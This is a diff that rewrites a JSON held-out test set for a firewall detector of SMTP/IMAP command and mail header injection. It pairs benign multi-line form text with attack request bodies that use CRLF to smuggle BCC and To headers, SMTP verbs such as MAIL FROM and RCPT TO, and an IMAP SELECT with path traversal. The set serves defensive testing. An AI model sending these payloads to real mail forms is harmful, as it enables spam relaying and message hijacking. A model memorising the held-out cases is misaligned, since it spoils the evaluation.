@@ -1,19 +1,145 @@
 {
-  "class": "mail-command",
-  "note": "Mail command and header injection: CRLF sequences followed by SMTP verbs (MAIL FROM, RCPT TO, DATA, RSET, HELO, VRFY) or injected mail headers (BCC:, CC:, To:, Subject:) and IMAP tagged commands in parameters. Benign look-alikes are multi-line form text and mail-topic prose with no verb following the newline.",
+  "schema_version": 1,
+  "description": "Held-out set for issue #149 (SMTP/IMAP command and header injection). Self-authored, synthetic, example.com and documentation addresses only; not derived from GoTestWAF payload strings. Attack cases (expect=block) carry line-break-plus-verb SMTP dialogue or mail headers in request values; benign cases (expect=allow) are ordinary multi-line prose and address book text. Recorded on main before the detection change; never tune against these cases, add new ones instead.",
   "cases": [
-    {"id": "mail-a1", "kind": "attack", "method": "POST", "path": "/contact", "body": "email=victim%40example.com%0d%0aBCC%3Aattacker%40evil.com", "note": "CRLF then injected BCC header"},
-    {"id": "mail-a2", "kind": "attack", "method": "POST", "path": "/contact", "body": "message=Hi%0d%0a%0d%0aMAIL+FROM%3Aattacker%40evil.com", "note": "blank line then SMTP MAIL FROM"},
-    {"id": "mail-a3", "kind": "attack", "method": "POST", "path": "/contact", "body": "subject=Hello%0d%0aRCPT+TO%3Aattacker%40evil.com", "note": "header break then RCPT TO"},
-    {"id": "mail-a4", "kind": "attack", "method": "POST", "path": "/contact", "body": "email=x%40y.z%0d%0aDATA%0d%0aspam+body", "note": "DATA verb after CRLF"},
-    {"id": "mail-a5", "kind": "attack", "method": "POST", "path": "/webmail", "body": "folder=INBOX%0d%0aA001+SELECT+%22..%2F..%2Fetc%22", "note": "IMAP tagged SELECT command"},
-    {"id": "mail-a6", "kind": "attack", "method": "POST", "path": "/contact", "body": "name=John%0d%0aRSET%0d%0aQUIT", "note": "RSET/QUIT verb chain"},
-    {"id": "mail-a7", "kind": "attack", "method": "POST", "path": "/contact", "body": "email=victim%40example.com%0d%0aTo%3Avictim2%40example.com%0d%0aSubject%3Awin", "note": "multiple injected headers"},
-    {"id": "mail-a8", "kind": "attack", "method": "GET", "path": "/feedback?from=guest%40example.com%0d%0aVRFY+root", "note": "VRFY verb via query parameter"},
-    {"id": "mail-b1", "kind": "benign", "method": "POST", "path": "/contact", "body": "message=Line+one+about+tomorrow%27s+meeting.%0d%0aLine+two+confirms+the+time.", "note": "multi-line message body"},
-    {"id": "mail-b2", "kind": "benign", "method": "POST", "path": "/contact", "body": "message=Can+you+send+the+invoice+to+accounting+when+ready%3F", "note": "send as prose verb"},
-    {"id": "mail-b3", "kind": "benign", "method": "POST", "path": "/contact", "body": "address=PO+Box+123%0d%0aC%2FO+John+Smith", "note": "mailing address with newline"},
-    {"id": "mail-b4", "kind": "benign", "method": "POST", "path": "/notes", "body": "essay=Compare+SMTP+and+IMAP+protocols+for+our+class.%0d%0aBoth+are+older+than+HTTP.", "note": "protocol names in prose"},
-    {"id": "mail-b5", "kind": "benign", "method": "POST", "path": "/contact", "body": "subject=Question+about+delivery+times", "note": "ordinary subject line"}
+    {
+      "id": "mail-a1",
+      "expect": "block",
+      "method": "POST",
+      "path": "/contact",
+      "body": "email=victim%40example.com%0d%0aBCC%3Aattacker%40evil.com",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "CRLF then injected BCC header"
+    },
+    {
+      "id": "mail-a2",
+      "expect": "block",
+      "method": "POST",
+      "path": "/contact",
+      "body": "message=Hi%0d%0a%0d%0aMAIL+FROM%3Aattacker%40evil.com",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "blank line then SMTP MAIL FROM"
+    },
+    {
+      "id": "mail-a3",
+      "expect": "block",
+      "method": "POST",
+      "path": "/contact",
+      "body": "subject=Hello%0d%0aRCPT+TO%3Aattacker%40evil.com",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "header break then RCPT TO"
+    },
+    {
+      "id": "mail-a4",
+      "expect": "block",
+      "method": "POST",
+      "path": "/contact",
+      "body": "email=x%40y.z%0d%0aDATA%0d%0aspam+body",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "DATA verb after CRLF"
+    },
+    {
+      "id": "mail-a5",
+      "expect": "block",
+      "method": "POST",
+      "path": "/webmail",
+      "body": "folder=INBOX%0d%0aA001+SELECT+%22..%2F..%2Fetc%22",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "IMAP tagged SELECT command"
+    },
+    {
+      "id": "mail-a6",
+      "expect": "block",
+      "method": "POST",
+      "path": "/contact",
+      "body": "name=John%0d%0aRSET%0d%0aQUIT",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "RSET/QUIT verb chain"
+    },
+    {
+      "id": "mail-a7",
+      "expect": "block",
+      "method": "POST",
+      "path": "/contact",
+      "body": "email=victim%40example.com%0d%0aTo%3Avictim2%40example.com%0d%0aSubject%3Awin",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "multiple injected headers"
+    },
+    {
+      "id": "mail-a8",
+      "expect": "block",
+      "method": "GET",
+      "path": "/feedback?from=guest%40example.com%0d%0aVRFY+root",
+      "note": "VRFY verb via query parameter"
+    },
+    {
+      "id": "mail-b1",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/contact",
+      "body": "message=Line+one+about+tomorrow%27s+meeting.%0d%0aLine+two+confirms+the+time.",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "multi-line message body"
+    },
+    {
+      "id": "mail-b2",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/contact",
+      "body": "message=Can+you+send+the+invoice+to+accounting+when+ready%3F",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "send as prose verb"
+    },
+    {
+      "id": "mail-b3",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/contact",
+      "body": "address=PO+Box+123%0d%0aC%2FO+John+Smith",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "mailing address with newline"
+    },
+    {
+      "id": "mail-b4",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/notes",
+      "body": "essay=Compare+SMTP+and+IMAP+protocols+for+our+class.%0d%0aBoth+are+older+than+HTTP.",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "protocol names in prose"
+    },
+    {
+      "id": "mail-b5",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/contact",
+      "body": "subject=Question+about+delivery+times",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "ordinary subject line"
+    }
   ]
 }
